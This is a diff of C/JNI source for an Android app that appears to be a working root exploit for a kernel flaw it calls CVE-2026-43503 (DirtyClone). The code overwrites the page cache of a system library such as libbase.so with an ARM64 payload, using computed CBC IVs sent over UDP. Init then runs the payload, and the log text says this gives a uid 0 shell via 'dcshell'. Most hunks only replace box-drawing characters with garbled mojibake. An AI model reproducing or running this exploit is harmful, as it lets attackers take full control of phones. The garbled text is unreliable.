+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * ARM64 B (unconditional branch) encoding
  * B +offset: 0x14 | (imm26 & 0x3FFFFFF)
  * imm26 = offset_bytes / 4
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static uint32_t encode_arm64_b(int32_t offset_bytes) {
     int32_t imm26 = offset_bytes / 4;
@@ -1113,9 +1115,9 @@ static uint32_t invert_prologue_insn(uint32_t insn) {
     return 0xD503201F;  /* NOP */
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * JNI Entry Point
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 JNIEXPORT jstring JNICALL
 Java_com_dirty_clone_Native_nativeExploit(
@@ -1152,7 +1154,7 @@ Java_com_dirty_clone_Native_nativeExploit(
         }
     }
 
-    /* ─── Load the init-side core payload (position independent, ~0.5 KB) ─── */
+    /* â”€â”€â”€ Load the init-side core payload (position independent, ~0.5 KB) â”€â”€â”€ */
     jsize core_len = (*env)->GetArrayLength(env, jPayloadTemplate);
     if (core_len < 64 || (core_len % 4) != 0) {
         log_append("ERROR: core payload size %d invalid\n", (int)core_len);
@@ -1169,19 +1171,29 @@ Java_com_dirty_clone_Native_nativeExploit(
     g_payload_bytes = core;
     g_payload_byte_count = core_size;
 
-    int icv_len = (int)hmacTruncBytes;  /* ICV (Integrity Check Value) length — HMAC-SHA256 truncated to this many bytes per RFC 4303 Section 2.6; passed from Java based on SA config */
+    int icv_len = (int)hmacTruncBytes;  /* ICV (Integrity Check Value) length â€” HMAC-SHA256 truncated to this many bytes per RFC 4303 Section 2.6; passed from Java based on SA config */
     if (icv_len < 4 || icv_len > 32) {
         log_append("ERROR: HMAC truncation %d bytes invalid\n", icv_len);
         goto dfi_done;
     }
     log_append("HMAC ICV length: %d bytes\n", icv_len);
 
-    /* ─── STEP A: ELF Parse libbase.so ─── */
-    const char *libbase_path = resolve_libbase_path();
-    log_append("\n=== STEP A: ELF Parse %s ===\n", libbase_path);
+    /* â”€â”€â”€ STEP A: ELF Parse libbase.so / libc++.so â”€â”€â”€ */
+    const char *libbase_path = NULL;
     elf_result_t elf;
-    if (parse_elf_find_logmessage(libbase_path, &elf, 8, core_size) < 0) {
-        log_append("\nFATAL: ELF parse failed. Aborting.\n");
+    memset(&elf, 0, sizeof(elf));
+    for (int ci = 0; LIBBASE_CANDIDATES[ci]; ci++) {
+        const char *cand = LIBBASE_CANDIDATES[ci];
+        if (access(cand, R_OK) != 0) continue;
+        log_append("\n=== STEP A: ELF Parse %s ===\n", cand);
+        if (parse_elf_find_logmessage(cand, &elf, 8, core_size) == 0) {
+            libbase_path = cand;
+            break;
+        }
+        log_append("ELF: candidate %s did not yield a usable symbol; trying next\n", cand);
+    }
+    if (!libbase_path) {
+        log_append("\nFATAL: ELF parse failed on all candidates. Aborting.\n");
         goto dfi_done;
     }
 
@@ -1198,11 +1210,11 @@ Java_com_dirty_clone_Native_nativeExploit(
     log_append("  BTI skip:        %d bytes\n", bti_skip);
     log_append("  Prologue:        %d instructions\n", pro_count);
 
-    /* ─── STEP B: Build the replacement body ───
+    /* â”€â”€â”€ STEP B: Build the replacement body â”€â”€â”€
      *
      * The payload is self-contained: replay the target's own prologue, run the
      * init-side core, replay a generated epilogue and return.  The original
-     * body is never needed, so any function large enough is a valid target —
+     * body is never needed, so any function large enough is a valid target â€”
      * no NOP-slotted template and no branch into a stale epilogue.
      */
     log_append("\n=== STEP B: Build replacement body ===\n");
@@ -1268,7 +1280,7 @@ Java_com_dirty_clone_Native_nativeExploit(
     log_append("  Final payload: %d bytes (+%d landing pad), function %d bytes\n",
                final_size, bti_skip, func_size);
 
-    /* ─── STEP C: CBC IV Computation ─── */
+    /* â”€â”€â”€ STEP C: CBC IV Computation â”€â”€â”€ */
     log_append("\n=== STEP C: CBC IV Setup ===\n");
 
     /* Emit hex dump of payload bytes */
@@ -1291,7 +1303,7 @@ Java_com_dirty_clone_Native_nativeExploit(
             flush_to_ui(hexline);
             __android_log_print(ANDROID_LOG_DEBUG, TAG, "%s", hexline);
         }
-        flush_to_ui("    CBC IV computation — deterministic, zero brute force\n\n");
+        flush_to_ui("    CBC IV computation â€” deterministic, zero brute force\n\n");
         __android_log_print(ANDROID_LOG_DEBUG, TAG, "CBC IV computation...");
     }
 
@@ -1321,8 +1333,8 @@ Java_com_dirty_clone_Native_nativeExploit(
         goto dfi_done;
     }
 
-    int payload_file_offset = func_file_offset + bti_skip;  /* File offset where payload overwrites begin — skips BTI/PAC landing pad to preserve it */
-    int original_read_size = ((payload_size + 15) / 16) * 16;  /* Round up payload_size to next 16-byte boundary — CBC operates on full 16-byte blocks, partial last block needs original bytes for padding */
+    int payload_file_offset = func_file_offset + bti_skip;  /* File offset where payload overwrites begin â€” skips BTI/PAC landing pad to preserve it */
+    int original_read_size = ((payload_size + 15) / 16) * 16;  /* Round up payload_size to next 16-byte boundary â€” CBC operates on full 16-byte blocks, partial last block needs original bytes for padding */
     original = (uint8_t *)malloc(original_read_size);
     if (!original) {
         log_append("ERROR: malloc(%d) for original bytes failed\n", original_read_size);
@@ -1355,8 +1367,8 @@ Java_com_dirty_clone_Native_nativeExploit(
     /* Phase 1 block: first 16 bytes -> disable instruction (RETAA + NOPs) */
     uint8_t phase1_block[16];
     memcpy(phase1_block, &phase1_enc, 4);
-    /* Fill remaining 12 bytes with NOP — pads the 16-byte CBC block so only word 0 (RETAA/RET/B) is active */
-    uint32_t nop_enc = 0xD503201F;  /* ARM64 NOP (HINT #0) — harmless padding; execution never reaches these after RETAA/RET */
+    /* Fill remaining 12 bytes with NOP â€” pads the 16-byte CBC block so only word 0 (RETAA/RET/B) is active */
+    uint32_t nop_enc = 0xD503201F;  /* ARM64 NOP (HINT #0) â€” harmless padding; execution never reaches these after RETAA/RET */
     for (int i = 1; i < 4; i++)
         memcpy(phase1_block + i * 4, &nop_enc, 4);
 
@@ -1373,7 +1385,7 @@ Java_com_dirty_clone_Native_nativeExploit(
         log_append("Restore point saved: %d bytes at 0x%x\n", payload_size, payload_file_offset);
     }
 
-    /* No pre-scan or skip optimization — every block is written unconditionally.
+    /* No pre-scan or skip optimization â€” every block is written unconditionally.
      * On re-frag, page cache already contains payload bytes, so old == desired
      * for most blocks. The CBC IV math handles this correctly (produces a
      * no-op write). Writing all blocks eliminates the dangerous partial-state
@@ -1381,7 +1393,7 @@ Java_com_dirty_clone_Native_nativeExploit(
     log_append("Targets: %d blocks to write (all blocks, no skip optimization)\n",
                total_blocks);
 
-    /* ─── STEP D: Three-Phase Block Write (CBC 16-byte) ─── */
+    /* â”€â”€â”€ STEP D: Three-Phase Block Write (CBC 16-byte) â”€â”€â”€ */
     log_append("\n=== STEP D: Three-Phase Write (CBC 16-byte blocks) ===\n");
 
     int udp_sock = create_udp_socket(encapPort, senderPort);
@@ -1405,7 +1417,7 @@ Java_com_dirty_clone_Native_nativeExploit(
     writes_ok = 0;
     writes_fail = 0;
 
-    /* ── Phase 1: Disable function (write RETAA+NOPs as block 0) ── */
+    /* â”€â”€ Phase 1: Disable function (write RETAA+NOPs as block 0) â”€â”€ */
     log_append("\n--- Phase 1: Disable at offset 0x%x (16-byte block) ---\n",
                payload_file_offset);
     flush_to_ui("[P1] Writing RETAA+NOPs block...\n");
@@ -1426,18 +1438,18 @@ Java_com_dirty_clone_Native_nativeExploit(
             flush_to_ui("[P1] FAILED!\n");
             writes_fail++;
         } else {
-            /* rc is always 1 — do_cbc_block_splice no longer returns 0 (skip removed).
+            /* rc is always 1 â€” do_cbc_block_splice no longer returns 0 (skip removed).
              * On re-frag where old == desired, the CBC IV produces a no-op write
              * which is safe and keeps the block sequence complete. */
             writes_ok++;
             log_append("  Phase 1 OK: RETAA+NOPs block written\n");
-            flush_to_ui("[P1] OK — RETAA+NOPs written\n");
+            flush_to_ui("[P1] OK â€” RETAA+NOPs written\n");
         }
     }
 
     usleep(10000);
 
-    /* ── Phase 2: Write payload body (blocks 1 through total_blocks-1) ── */
+    /* â”€â”€ Phase 2: Write payload body (blocks 1 through total_blocks-1) â”€â”€ */
     log_append("\n--- Phase 2: Payload body (blocks 1-%d) ---\n", total_blocks - 1);
     {
         int p2_ok = 0;
@@ -1461,7 +1473,7 @@ Java_com_dirty_clone_Native_nativeExploit(
                 memcpy(blk_desired + blen, original + off + blen, 16 - blen);
             }
 
-            /* No skip optimization — every block is written unconditionally.
+            /* No skip optimization â€” every block is written unconditionally.
              * When blk_old == blk_desired (re-frag case), the CBC IV math
              * produces a no-op write that leaves the page cache unchanged.
              * This eliminates the dangerous partial-state window between
@@ -1495,7 +1507,7 @@ Java_com_dirty_clone_Native_nativeExploit(
 
     usleep(10000);
 
-    /* ── Phase 3: Activate payload (overwrite block 0 with actual entry) ──
+    /* â”€â”€ Phase 3: Activate payload (overwrite block 0 with actual entry) â”€â”€
      *
      * CRITICAL: After Phase 1, the page cache at block 0 contains
      * phase1_block (RETAA+NOPs), NOT the original file content.
@@ -1522,13 +1534,13 @@ Java_com_dirty_clone_Native_nativeExploit(
             flush_to_ui("[P3] FAILED!\n");
             writes_fail++;
         } else {
-            /* rc is always 1 — do_cbc_block_splice no longer returns 0 (skip removed).
+            /* rc is always 1 â€” do_cbc_block_splice no longer returns 0 (skip removed).
              * Phase 3 writes the payload entry block over the Phase 1 RETAA+NOPs.
              * On re-frag, old_content (phase1_block) will differ from entry_desired
              * (payload[0..15]) so this is always a real write. */
             writes_ok++;
             log_append("  Phase 3 OK: ACTIVATED\n");
-            flush_to_ui("[P3] OK — payload entry written\n");
+            flush_to_ui("[P3] OK â€” payload entry written\n");
         }
     }
 
@@ -1540,13 +1552,13 @@ Java_com_dirty_clone_Native_nativeExploit(
     log_append("\nWrite summary: %d OK, %d failed (%.1fs total)\n",
                writes_ok, writes_fail, total_write_time);
 
-    /* ─── STEP E: Verify via mmap ─── */
+    /* â”€â”€â”€ STEP E: Verify via mmap â”€â”€â”€ */
     log_append("\n=== STEP E: Verification ===\n");
     usleep(50000);  /* let kernel flush */
 
     int vrc = verify_write(libbase_path, payload_file_offset, payload, payload_size);
     if (vrc == 0) {
-        log_append("\n*** PAGE CACHE MODIFIED — PAYLOAD DEPLOYED ***\n");
+        log_append("\n*** PAGE CACHE MODIFIED â€” PAYLOAD DEPLOYED ***\n");
 
         /* Pin the payload page and drive init's reaper/log path while it is
          * still resident.  Without the pin the page can be evicted before
@@ -1562,12 +1574,12 @@ Java_com_dirty_clone_Native_nativeExploit(
             g_pin_map = pin;
             g_pin_len = pin_len;
             g_pin_fd = target_fd;
-            log_append("Page pinned (%zu bytes) — triggering init reaper\n",
+            log_append("Page pinned (%zu bytes) â€” triggering init reaper\n",
                        pin_len);
         } else {
             if (pin != MAP_FAILED) munmap(pin, pin_len);
             g_pin_fd = target_fd;
-            log_append("Page pin failed (%s) — keeping fd open\n",
+            log_append("Page pin failed (%s) â€” keeping fd open\n",
                        strerror(errno));
         }
         /* One adopted orphan is enough.  The readiness barrier below waits
@@ -1579,13 +1591,13 @@ Java_com_dirty_clone_Native_nativeExploit(
         int still = verify_write(libbase_path, payload_file_offset,
                                  payload, payload_size);
         if (still == 0) {
-            log_append("*** PAYLOAD LIVE — init executes it on its next log call ***\n");
+            log_append("*** PAYLOAD LIVE â€” init executes it on its next log call ***\n");
             log_append("*** The app cannot connect to an init socket (SELinux); ***\n");
             log_append("*** run client/dcshell from adb for the uid 0 shell. ***\n");
             flush_to_ui("[WH]\nPayload deployed. Connect with dcshell from adb.\n");
         } else {
             log_append("*** Payload page was reclaimed before init ran it ***\n");
-            flush_to_ui("[ERR] Payload page reclaimed — retry or reboot.\n");
+            flush_to_ui("[ERR] Payload page reclaimed â€” retry or reboot.\n");
         }
     } else {
         log_append("\n*** VERIFICATION: some bytes differ (see above) ***\n");
@@ -1824,7 +1836,7 @@ Java_com_dirty_clone_Native_nativeGroProbe(
     return (*env)->NewStringUTF(env, out);
 }
 
-/* ═══════════════════════════════════════════════════════════════════════
+/* â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•
  * CVE-2026-43503 (DirtyClone) relay activation.
  *
  * The GRO writer writes one byte per packet and scrambles the 15 bytes that
@@ -1832,7 +1844,7 @@ Java_com_dirty_clone_Native_nativeGroProbe(
  * (InitLogging, called once at boot) with ascending writes, and then the hot
  * ~LogMessage entry is replaced by a 4-byte branch to it.  The branch write
  * only dirties the 15 bytes after the entry, which are dead by then.
- * ═══════════════════════════════════════════════════════════════════════ */
+ * â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â•â• */
 
 static uint32_t g_gro_spi;
 static int g_gro_delay_us = 2000;
@@ -2004,7 +2016,7 @@ Java_com_dirty_clone_Native_nativeGroRelay(
         int n = ifd >= 0 ? (int)pread(ifd, &first, 4, (off_t)elf.func_offset) : 0;
         if (ifd >= 0) close(ifd);
         if (n == 4 && (first & 0xFC000000u) == 0x14000000u) {
-            log_append("gro: already patched (B 0x%08x at ~LogMessage) — restore or reboot\n", first);
+            log_append("gro: already patched (B 0x%08x at ~LogMessage) â€” restore or reboot\n", first);
             free(core);
             return (*env)->NewStringUTF(env, g_log);
         }
